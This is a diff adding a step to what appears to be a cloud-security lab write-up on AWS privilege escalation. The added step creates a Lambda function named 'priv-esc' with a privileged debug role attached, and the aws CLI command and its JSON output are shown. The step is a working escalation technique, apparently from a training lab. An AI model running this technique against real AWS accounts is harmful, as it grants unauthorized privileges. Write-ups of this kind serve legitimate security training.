@@ -276,6 +276,44 @@ First ill create the python script with the help of AI
 
 Then ill zip the file
 
+```python
+❯❯❯ aws lambda create-function \
+  --function-name priv-esc \
+  --runtime python3.12 \
+  --role 'arn:aws:iam::102156247277:role/cg-debug-role-lab' \
+  --handler lambda_function.lambda_handler \
+  --zip-file fileb://function.zip \
+  --profile lambdaManager --region us-east-1
+{
+    "FunctionName": "priv-esc",
+    "FunctionArn": "arn:aws:lambda:us-east-1:102156247277:function:priv-esc",
+    "Runtime": "python3.12",
+    "Role": "arn:aws:iam::102156247277:role/cg-debug-role-lab",
+    "Handler": "lambda_function.lambda_handler",
+    "CodeSize": 429,
+    "Description": "",
+    "Timeout": 3,
+    "MemorySize": 128,
+    "LastModified": "2026-12-15T20:20:48.554+0000",
+    "CodeSha256": "9TiGZkGb2Miy/VHNkSPWz4MjYH9Mr4bATl5cCne9r2g=",
+    "Version": "$LATEST",
+    "TracingConfig": {
+        "Mode": "PassThrough"
+    },
+    "RevisionId": "698ac024-604d-4e2a-a028-c1269917eeb2",
+    "State": "Pending",
+    "StateReason": "The function is being created.",
+    "StateReasonCode": "Creating",
+    "PackageType": "Zip",
+    "Architectures": [
+        "x86_64"
+    ],
+    "EphemeralStorage": {
+        "Size": 512
+```
+
+Then ill create a new function, giving it the role that will execute the code, and also the zip file
+
 
 
 
